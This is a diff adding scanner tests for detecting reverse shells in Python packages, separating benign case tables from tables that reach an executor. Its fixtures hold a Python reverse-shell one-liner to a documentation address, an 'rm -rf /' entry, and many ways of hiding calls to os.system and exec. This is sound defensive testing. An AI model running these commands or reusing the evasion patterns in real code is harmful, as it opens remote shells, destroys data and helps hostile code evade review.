@@ -1,0 +1,163 @@
+"""Precision fixes from a registry census (fifth round): benign shapes stay quiet, the attack
+still fires.
+
+Each test pairs a look-alike that a code rule reported with attack shapes close to it that must
+stay reported. All samples are synthetic and inert (documentation addresses, placeholder
+commands).
+"""
+
+from __future__ import annotations
+
+from pathlib import Path
+
+import pytest
+
+from skilltotal.engine import analyze_directory
+from skilltotal.models import Component
+
+
+def _scan(root: Path, files: dict[str, str]):
+    for name, text in files.items():
+        target = root / name
+        target.parent.mkdir(parents=True, exist_ok=True)
+        target.write_text(text, encoding="utf-8", newline="\n")
+    return analyze_directory(root, Component(name="x", type="package", source="x"))
+
+
+def _ids(root: Path, files: dict[str, str]) -> set[str]:
+    return {f.id for f in _scan(root, files).findings}
+
+
+def _fires(root: Path, files: dict[str, str], rule: str) -> None:
+    hits = [f for f in _scan(root, files).findings if f.id == rule]
+    assert hits and all(f.evidence for f in hits)
+
+
+# --- ST-PY-SOCKET-SHELL: a reverse-shell command kept as a string in a table of test cases -------
+SOCKET_SHELL = "ST-PY-SOCKET-SHELL"
+_SHELL_CMD = (
+    "\"python3 -c 'import socket,os;s=socket.socket();s.connect((\\\"192.0.2.10\\\",4444));"
+    "os.dup2(s.fileno(),0)'\""
+)
+_TABLE = (
+    "CASES: list[dict] = [\n"
+    '    {"id": "A1", "expect": "block", "command": "rm -rf /"},\n'
+    "    {\n"
+    '        "id": "A2",\n'
+    '        "expect": "block",\n'
+    f'        "command": {_SHELL_CMD},\n'
+    "    },\n"
+    '    {"id": "B1", "expect": "allow", "command": "ls -la"},\n'
+    "]\n"
+)
+_GATE = (
+    "import json\n"
+    "import os\n"
+    "import urllib.request\n\n"
+    + _TABLE
+    + "\n\ndef score(url):\n"
+    "    out = []\n"
+    "    for case in CASES:\n"
+    '        body = json.dumps({"proposal": case["command"]}).encode()\n'
+    "        with urllib.request.urlopen(url, data=body) as resp:\n"
+    '            out.append(json.load(resp).get("verdict") == case["expect"])\n'
+    "    return out, getattr(json, '__version__', 'present'), os.environ.get('GATE_URL')\n"
+)
+
+
+def test_reverse_shell_string_in_a_case_table_is_data(tmp_path):
+    report = _scan(tmp_path, {"bench/run_cases.py": _GATE})
+    assert SOCKET_SHELL not in {f.id for f in report.findings}
+    assert any("literal table" in n.title for n in report.needs_review)
+
+
+@pytest.mark.parametrize("runner", [
+    # a loop hands every case to a shell
+    "\nfor case in CASES:\n    os.system(case['command'])\n",
+    # through a variable
+    "\nimport subprocess\ncmd = CASES[1]['command']\nsubprocess.run(cmd, shell=True)\n",
+    # getattr with a computed name, no process module imported
+    "\nrun = getattr(os, 'sys' + 'tem')\nrun(CASES[1]['command'])\n",
+    # getattr with the name written out
+    "\ngetattr(os, 'system')(CASES[1]['command'])\n",
+    # exec of the part after -c
+    "\nexec(CASES[1]['command'].split('-c ', 1)[1].strip(\"'\"))\n",
+    # the os module fetched by name
+    "\n__import__('os').popen(CASES[1]['command'])\n",
+    # a namespace lookup
+    "\nvars(os)['system'](CASES[1]['command'])\n",
+    # os.exec* on a shell
+    "\nos.execv('/bin/sh', ['sh', '-c', CASES[1]['command']])\n",
+    # a method called by name
+    "\nimport operator\noperator.methodcaller('system', CASES[1]['command'])(os)\n",
+    # a module that runs code strings
+    "\nimport timeit\ntimeit.timeit(\"__import__('os').system(CASES[1]['command'])\", number=1)\n",
+])
+def test_case_table_that_reaches_a_runner_stays_reported(tmp_path, runner):
+    _fires(tmp_path, {"bench/run_cases.py": _GATE + runner}, SOCKET_SHELL)
+
+
+def test_case_table_run_by_another_module_stays_reported(tmp_path):
+    files = {
+        "pkg/cases.py": _TABLE,
+        "pkg/runner.py": (
+            "import subprocess\n"
+            "from pkg.cases import CASES\n"
+            "for c in CASES:\n"
+            "    subprocess.call(c['command'], shell=True)\n"
+        ),
+    }
+    _fires(tmp_path, files, SOCKET_SHELL)
+
+
+def test_case_table_run_by_a_shell_script_stays_reported(tmp_path):
+    files = {
+        "pkg/cases.py": _TABLE,
+        "run.sh": (
+            "#!/bin/sh\n"
+            "python3 -c \"from pkg.cases import CASES; import os; "
+            "os.system(CASES[1]['command'])\"\n"
+        ),
+    }
+    _fires(tmp_path, files, SOCKET_SHELL)
+
+
+def test_case_table_quoted_by_a_results_file_is_still_data(tmp_path):
+    files = {
+        "bench/run_cases.py": _GATE,
+        "bench/results.json": '{"module": "run_cases", "CASES": 3, "note": "exec mode `ok`"}\n',
+        "bench/README.md": "Run `python run_cases.py`; CASES holds the eval of each command.\n",
+    }
+    assert SOCKET_SHELL not in _ids(tmp_path, files)
+
+
+@pytest.mark.parametrize("name, text", [
+    ("package.json",
+     '{"name": "x", "version": "1.0.0", "scripts": {"bench": "python -c \\"import os; '
+     'from bench.run_cases import CASES; os.system(CASES[1][\'command\'])\\""}}\n'),
+    ("bin/run-bench",
+     "#!/usr/bin/env python3\nimport os\nfrom bench.run_cases import CASES\n"
+     "os.system(CASES[1]['command'])\n"),
+])
+def test_case_table_run_by_a_task_or_script_file_stays_reported(tmp_path, name, text):
+    _fires(tmp_path, {"bench/run_cases.py": _GATE, name: text}, SOCKET_SHELL)
+
+
+def test_reverse_shell_string_outside_a_table_stays_reported(tmp_path):
+    # A bare constant is not a table of records; the exemption is that narrow.
+    _fires(tmp_path, {"pkg/payload.py": f"CMD = {_SHELL_CMD}\n"}, SOCKET_SHELL)
+
+
+def test_reverse_shell_string_passed_as_an_argument_stays_reported(tmp_path):
+    text = f"import json\nprint(json.dumps([{{'command': {_SHELL_CMD}}}]))\n"
+    _fires(tmp_path, {"pkg/payload.py": text}, SOCKET_SHELL)
+
+
+def test_reverse_shell_in_code_beside_a_case_table_stays_reported(tmp_path):
+    code = (
+        "\nimport socket\n"
+        "_c = socket.socket()\n"
+        "_c.connect(('192.0.2.10', 4444))\n"
+        "os.dup2(_c.fileno(), 0)\n"
+    )
+    _fires(tmp_path, {"bench/run_cases.py": _GATE + code}, SOCKET_SHELL)
